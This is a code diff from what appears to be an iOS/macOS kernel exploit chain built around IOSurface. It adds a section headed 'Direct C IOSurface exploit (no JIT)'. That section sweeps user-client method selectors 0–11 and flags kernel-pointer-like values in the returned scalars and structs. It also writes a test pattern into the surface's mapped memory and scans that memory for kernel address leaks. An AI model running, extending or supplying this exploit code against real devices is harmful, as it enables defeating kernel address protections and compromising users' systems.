@@ -44342,20 +44342,26 @@ void r587_iosurface_jit_chain(void) {
                     kCFAllocatorDefault, 0,
                     &kCFTypeDictionaryKeyCallBacks,
                     &kCFTypeDictionaryValueCallBacks);
-                int sz2 = 0x1000;
+                int w = 64, h = 64, bpe = 4, bpr = 64 * 4;
+                int sz2 = bpr * h;
+                int pf = 0x42475241; /* BGRA */
                 CFNumberRef sv2 = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sz2);
                 CFDictionarySetValue(props2, CFSTR("IOSurfaceAllocSize"), sv2);
                 CFRelease(sv2);
-                int bpe = 4;
                 CFNumberRef bpe_v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpe);
                 CFDictionarySetValue(props2, CFSTR("IOSurfaceBytesPerElement"), bpe_v);
                 CFRelease(bpe_v);
-                int w = 64, h = 64;
+                CFNumberRef bpr_v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpr);
+                CFDictionarySetValue(props2, CFSTR("IOSurfaceBytesPerRow"), bpr_v);
+                CFRelease(bpr_v);
                 CFNumberRef wv = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &w);
                 CFNumberRef hv = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &h);
                 CFDictionarySetValue(props2, CFSTR("IOSurfaceWidth"), wv);
                 CFDictionarySetValue(props2, CFSTR("IOSurfaceHeight"), hv);
                 CFRelease(wv); CFRelease(hv);
+                CFNumberRef pf_v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &pf);
+                CFDictionarySetValue(props2, CFSTR("IOSurfacePixelFormat"), pf_v);
+                CFRelease(pf_v);
 
                 IOSurfaceRef surf = IOSurfaceCreate(props2);
                 CFRelease(props2);
@@ -44548,6 +44554,85 @@ void r587_iosurface_jit_chain(void) {
                         }
                         sigaction(SIGBUS, &ob, NULL);
                         sigaction(SIGSEGV, &os, NULL);
+                    }
+
+                    /* Phase 4b: Non-JIT fallback — direct C calls */
+                    if (!jit_ok) {
+                        rlog("\n--- Phase 4b: Direct C IOSurface exploit (no JIT) ---\n");
+
+                        /* Try all interesting selectors with the surface */
+                        uint32_t exploit_sels[] = {0, 1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11};
+                        for (int es = 0; es < 12; es++) {
+                            uint64_t sin4[4] = { surface_id, 0, 0, 0 };
+                            uint64_t sout4[8] = {0};
+                            uint32_t sout4_cnt = 8;
+                            uint8_t struct_buf[4096] = {0};
+                            size_t struct_buf_sz = 4096;
+
+                            kr = IOConnectCallMethod(conn, exploit_sels[es],
+                                sin4, 2, NULL, 0,
+                                sout4, &sout4_cnt,
+                                struct_buf, &struct_buf_sz);
+                            if (kr == KERN_SUCCESS) {
+                                rlog("  Sel %u: OK scalars=%u struct=%zu\n",
+                                     exploit_sels[es], sout4_cnt, struct_buf_sz);
+                                for (uint32_t j = 0; j < sout4_cnt && j < 8; j++) {
+                                    rlog("    s[%u]=0x%llx", j, (unsigned long long)sout4[j]);
+                                    if ((sout4[j] >> 40) == 0xFFFFFF)
+                                        rlog(" *** KERNEL PTR ***");
+                                    rlog("\n");
+                                }
+                                if (struct_buf_sz > 0 && struct_buf_sz <= 4096) {
+                                    uint64_t *qw = (uint64_t *)struct_buf;
+                                    int nqw = (int)(struct_buf_sz / 8);
+                                    if (nqw > 16) nqw = 16;
+                                    for (int q = 0; q < nqw; q++) {
+                                        if (qw[q] != 0) {
+                                            rlog("    struct[%d]=0x%llx", q, (unsigned long long)qw[q]);
+                                            if ((qw[q] >> 40) == 0xFFFFFF)
+                                                rlog(" *** KERNEL PTR ***");
+                                            rlog("\n");
+                                        }
+                                    }
+                                }
+                            }
+                        }
+
+                        /* Try IOSurface lock/get base address */
+                        uint32_t seed = 0;
+                        kr = IOSurfaceLock(surf, 0, &seed);
+                        rlog("\n  IOSurfaceLock: kr=%d seed=0x%x\n", kr, seed);
+                        void *base = IOSurfaceGetBaseAddress(surf);
+                        rlog("  BaseAddress: %p\n", base);
+                        size_t alloc_sz = IOSurfaceGetAllocSize(surf);
+                        rlog("  AllocSize: %zu\n", alloc_sz);
+
+                        if (base) {
+                            /* Write pattern and verify it persists */
+                            memset(base, 0x41, 64);
+                            rlog("  Wrote 0x41 pattern to base\n");
+                            uint8_t *bp = (uint8_t *)base;
+                            rlog("  Readback: %02x%02x%02x%02x\n",
+                                 bp[0], bp[1], bp[2], bp[3]);
+
+                            /* Scan mapped memory for kernel pointers */
+                            uint64_t *scan = (uint64_t *)base;
+                            int kptr_count = 0;
+                            for (size_t off = 64; off < alloc_sz / 8; off++) {
+                                if ((scan[off] >> 40) == 0xFFFFFF) {
+                                    rlog("  *** KPTR at base+0x%zx: 0x%llx ***\n",
+                                         off * 8, (unsigned long long)scan[off]);
+                                    if (++kptr_count >= 10) break;
+                                }
+                            }
+                            if (kptr_count == 0)
+                                rlog("  No kernel pointers in surface backing store\n");
+                        }
+                        IOSurfaceUnlock(surf, 0, &seed);
+
+                        /* Try IOSurface use count manipulation */
+                        int32_t uc = IOSurfaceGetUseCount(surf);
+                        rlog("  UseCount: %d, InUse: %d\n", uc, IOSurfaceIsInUse(surf));
                     }
 
                     CFRelease(surf);
